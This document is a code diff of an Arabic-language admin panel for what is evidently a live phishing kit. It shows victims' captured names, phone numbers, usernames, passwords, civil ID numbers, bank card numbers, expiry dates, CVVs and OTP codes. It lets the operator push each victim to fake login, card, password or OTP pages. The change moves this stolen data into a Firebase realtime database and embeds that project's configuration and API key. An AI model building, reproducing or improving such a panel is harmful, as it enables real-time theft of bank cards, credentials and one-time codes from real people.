@@ -44,97 +44,138 @@
     </div>
   </div>
 
-  <script>
-    function loadOrders() {
-      const ordersContainer = document.getElementById("ordersList");
-      const ordersJson = localStorage.getItem("pendingOrdersList");
+ <script type="module">
+  import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
+  import { getDatabase, ref, onValue, update, remove, set } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-database.js";
 
-      if (!ordersJson) {
-        ordersContainer.innerHTML = '<div class="no-order">لا توجد طلبات معلقة حالياً... بانتظار تفاعل العملاء.</div>';
-        return;
-      }
+  const firebaseConfig = {
+    apiKey: "AIzaSyBDsepW5hK01cnMu0kiK5zjX7TGbE5hwYU",
+    authDomain: "bouby-adabd.firebaseapp.com",
+    databaseURL: "https://bouby-adabd-default-rtdb.asia-southeast1.firebasedatabase.app",
+    projectId: "bouby-adabd",
+    storageBucket: "bouby-adabd.firebasestorage.app",
+    messagingSenderId: "170206439865",
+    appId: "1:170206439865:web:3fa1ad8d98935d9de36e68",
+    measurementId: "G-34EWH2PZJM"
+  };
 
-      try {
-        const orders = JSON.parse(ordersJson);
-        if (!Array.isArray(orders) || orders.length === 0) {
-          ordersContainer.innerHTML = '<div class="no-order">لا توجد طلبات معلقة حالياً... بانتظار تفاعل العملاء.</div>';
-          return;
-        }
+  const app = initializeApp(firebaseConfig);
+  const db = getDatabase(app);
+  const ordersRef = ref(db, "orders");
 
-        let htmlContent = "";
-        orders.forEach(function(order, index) {
-          const clientId = order.id || ("client_" + index);
-          const fullName = order.fullName || order.name || "غير متوفر";
-          const mobile = order.mobile || order.phone || "غير متوفر";
-          const expiryAndCvv = order.expiry ? (order.expiry + " / " + (order.cvv || "")) : "غير متوفر";
-          const lastUpdate = order.lastUpdate || order.time || "الآن";
+  let currentOrdersList = [];
 
-          htmlContent += '<div class="order-card">';
-          htmlContent += '<p><strong>🆔 معرف العميل (ID):</strong> <span>' + clientId + '</span></p>';
-          htmlContent += '<p><strong>🎨 اللون المختار:</strong> <span>' + (order.color || "غير محدد") + '</span></p>';
-          htmlContent += '<p><strong>👤 اسم العميل:</strong> <span>' + fullName + '</span></p>';
-          htmlContent += '<p><strong>📱 رقم الهاتف:</strong> <span>' + mobile + '</span></p>';
-          htmlContent += '<p><strong>🧑‍💻 اسم المستخدم:</strong> <span class="data-highlight">' + (order.username || "غير متوفر") + '</span></p>';
-          htmlContent += '<p><strong>🪪 البطاقة المدنية:</strong> <span class="data-highlight">' + (order.civilId || "غير متوفر") + '</span></p>';
-          htmlContent += '<p><strong>🔑 كلمة المرور:</strong> <span class="data-highlight">' + (order.password || "غير متوفر") + '</span></p>';
-          htmlContent += '<p><strong>💳 اسم حامل البطاقة:</strong> <span class="data-highlight">' + (order.cardHolder || "غير متوفر") + '</span></p>';
-          htmlContent += '<p><strong>💳 رقم البطاقة البنكية:</strong> <span class="data-highlight">' + (order.cardNumber || "غير متوفر") + '</span></p>';
-          htmlContent += '<p><strong>📅 تاريخ الانتهاء / CVV:</strong> <span class="data-highlight">' + expiryAndCvv + '</span></p>';
-          htmlContent += '<p><strong>🔐 رمز التحقق (OTP):</strong> <span class="data-highlight" style="font-size: 16px; color: #4cd137;">' + (order.otpCode || "لم يكتبه بعد") + '</span></p>';
-          htmlContent += '<p><strong>⏰ آخر تحديث:</strong> <span>' + lastUpdate + '</span></p>';
+  function renderOrders(ordersData) {
+    const ordersContainer = document.getElementById("ordersList");
 
-          htmlContent += '<label for="pageSelect_' + index + '">اختر وجهة هذا العميل التالية:</label>';
-          htmlContent += '<select id="pageSelect_' + index + '">';
-          htmlContent += '<option value="SIGIN.html">صفحة تسجيل الدخول (SIGIN.html)</option>';
-          htmlContent += '<option value="CODEE.html">صفحة رمز البطاقة (CODEE.html)</option>';
-          htmlContent += '<option value="PAS.html">صفحة كلمة المرور (PAS.html)</option>';
-          htmlContent += '<option value="data.html">صفحة بيانات الشخصية (data.html)</option>';
-          htmlContent += '<option value="CODA.html">صفحة رمز التحقق (CODA.html)</option>';
-          htmlContent += '<option value="waiting.html">صفحة الانتظار (waiting.html)</option>';
-          htmlContent += '<option value="CARDD.html">صفحة البطاقة (CARDD.html)</option>';
-          htmlContent += '</select>';
-
-          htmlContent += '<button type="button" onclick="approveSpecificOrder(' + index + ')">موافقة وتوجيه هذا العميل 🚀</button>';
-          htmlContent += '</div>';
-        });
-
-        ordersContainer.innerHTML = htmlContent;
-      } catch (err) {
-        ordersContainer.innerHTML = '<div class="no-order" style="color: #ff5252;">خطأ في قراءة بيانات الطلبات.</div>';
-      }
+    if (!ordersData || typeof ordersData !== "object") {
+      currentOrdersList = [];
+      ordersContainer.innerHTML = '<div class="no-order">لا توجد طلبات معلقة حالياً... بانتظار تفاعل العملاء.</div>';
+      return;
     }
 
-    function approveSpecificOrder(index) {
-      const select = document.getElementById("pageSelect_" + index);
-      if (!select) return;
+    const orders = Object.entries(ordersData).map(([key, value]) => ({
+      ...(value || {}),
+      id: (value && value.id) || key
+    }));
 
-      const chosenPage = select.value;
-      const orders = JSON.parse(localStorage.getItem("pendingOrdersList") || "[]");
-
-      if (orders[index]) {
-        localStorage.setItem("assignedPage", chosenPage);
-        localStorage.setItem("adminApproval", "approved");
-      }
-
-      alert("تمت الموافقة وتوجيه العميل بنجاح!");
-      loadOrders();
+    if (orders.length === 0) {
+      currentOrdersList = [];
+      ordersContainer.innerHTML = '<div class="no-order">لا توجد طلبات معلقة حالياً... بانتظار تفاعل العملاء.</div>';
+      return;
     }
 
-    function resetAll() {
+    currentOrdersList = orders;
+
+    let htmlContent = "";
+    orders.forEach(function(order, index) {
+      const clientId = order.id || ("client_" + index);
+      const fullName = order.fullName || order.name || "غير متوفر";
+      const mobile = order.mobile || order.phone || "غير متوفر";
+      const expiryAndCvv = order.expiry ? (order.expiry + " / " + (order.cvv || "")) : "غير متوفر";
+      const lastUpdate = order.lastUpdate || order.time || "الآن";
+      const statusBadge = order.status === "online" ? "🟢 متصل الآن" : "⚪ غير متصل";
+
+      htmlContent += '<div class="order-card">';
+      htmlContent += '<p><strong>🆔 معرف العميل (ID):</strong> <span>' + clientId + '</span> (' + statusBadge + ')</p>';
+      htmlContent += '<p><strong>🎨 اللون المختار:</strong> <span>' + (order.color || "غير محدد") + '</span></p>';
+      htmlContent += '<p><strong>👤 اسم العميل:</strong> <span>' + fullName + '</span></p>';
+      htmlContent += '<p><strong>📱 رقم الهاتف:</strong> <span>' + mobile + '</span></p>';
+      htmlContent += '<p><strong>🧑‍💻 اسم المستخدم:</strong> <span class="data-highlight">' + (order.username || "غير متوفر") + '</span></p>';
+      htmlContent += '<p><strong>🪪 البطاقة المدنية:</strong> <span class="data-highlight">' + (order.civilId || "غير متوفر") + '</span></p>';
+      htmlContent += '<p><strong>🔑 كلمة المرور:</strong> <span class="data-highlight">' + (order.password || "غير متوفر") + '</span></p>';
+      htmlContent += '<p><strong>💳 اسم حامل البطاقة:</strong> <span class="data-highlight">' + (order.cardHolder || "غير متوفر") + '</span></p>';
+      htmlContent += '<p><strong>💳 رقم البطاقة البنكية:</strong> <span class="data-highlight">' + (order.cardNumber || "غير متوفر") + '</span></p>';
+      htmlContent += '<p><strong>📅 تاريخ الانتهاء / CVV:</strong> <span class="data-highlight">' + expiryAndCvv + '</span></p>';
+      htmlContent += '<p><strong>🔐 رمز التحقق (OTP):</strong> <span class="data-highlight" style="font-size: 16px; color: #4cd137;">' + (order.otpCode || "لم يكتبه بعد") + '</span></p>';
+      htmlContent += '<p><strong>⏰ آخر تحديث:</strong> <span>' + lastUpdate + '</span></p>';
+
+      htmlContent += '<label for="pageSelect_' + index + '">اختر وجهة هذا العميل التالية:</label>';
+      htmlContent += '<select id="pageSelect_' + index + '">';
+      htmlContent += '<option value="SIGIN.html">صفحة تسجيل الدخول (SIGIN.html)</option>';
+      htmlContent += '<option value="CODEE.html">صفحة رمز البطاقة (CODEE.html)</option>';
+      htmlContent += '<option value="PAS.html">صفحة كلمة المرور (PAS.html)</option>';
+      htmlContent += '<option value="data.html">صفحة بيانات الشخصية (data.html)</option>';
+      htmlContent += '<option value="CODA.html">صفحة رمز التحقق (CODA.html)</option>';
+      htmlContent += '<option value="waiting.html">صفحة الانتظار (waiting.html)</option>';
+      htmlContent += '<option value="CARDD.html">صفحة البطاقة (CARDD.html)</option>';
+      htmlContent += '</select>';
+
+      htmlContent += '<button type="button" onclick="approveSpecificOrder(' + index + ')">موافقة وتوجيه هذا العميل 🚀</button>';
+      htmlContent += '</div>';
+    });
+
+    ordersContainer.innerHTML = htmlContent;
+  }
+
+  window.approveSpecificOrder = async function(index) {
+    const select = document.getElementById("pageSelect_" + index);
+    const targetOrder = currentOrdersList[index];
+    if (!select || !targetOrder || !targetOrder.id) return;
+
+    const chosenPage = select.value;
+
+    try {
+      await update(ref(db, "orders/" + targetOrder.id), {
+        redirectTo: chosenPage,
+        assignedPage: chosenPage,
+        adminApproval: "approved",
+        lastUpdate: new Date().toLocaleTimeString()
+      });
+      alert("تمت الموافقة وتوجيه العميل (" + targetOrder.id + ") إلى " + chosenPage + " بنجاح!");
+    } catch (err) {
+      console.error("Error approving order:", err);
+      alert("حدث خطأ أثناء إرسال التوجيه إلى قاعدة البيانات.");
+    }
+  };
+
+  window.resetAll = async function() {
+    try {
+      await set(ordersRef, null);
       localStorage.removeItem("pendingOrdersList");
       localStorage.removeItem("adminApproval");
       localStorage.removeItem("assignedPage");
-      localStorage.removeItem("currentClientId");
       alert("تم مسح كافة السجلات بنجاح!");
-      loadOrders();
+    } catch (err) {
+      console.error("Error resetting orders:", err);
+      alert("حدث خطأ أثناء مسح السجلات.");
     }
+  };
 
-    document.getElementById("refreshBtn").addEventListener("click", loadOrders);
-    document.getElementById("resetBtn").addEventListener("click", resetAll);
+  // مراقبة التحديثات لحظياً من Firebase لجميع الأجهزة
+  onValue(ordersRef, (snapshot) => {
+    renderOrders(snapshot.val());
+  });
 
-    setInterval(loadOrders, 8000);
-    window.addEventListener("load", loadOrders);
-  </script>
+  document.getElementById("refreshBtn").addEventListener("click", () => {
+    renderOrders(currentOrdersList.reduce((acc, item) => {
+      if (item && item.id) acc[item.id] = item;
+      return acc;
+    }, {}));
+  });
+
+  document.getElementById("resetBtn").addEventListener("click", window.resetAll);
+</script>
 
 </body>
 </html>
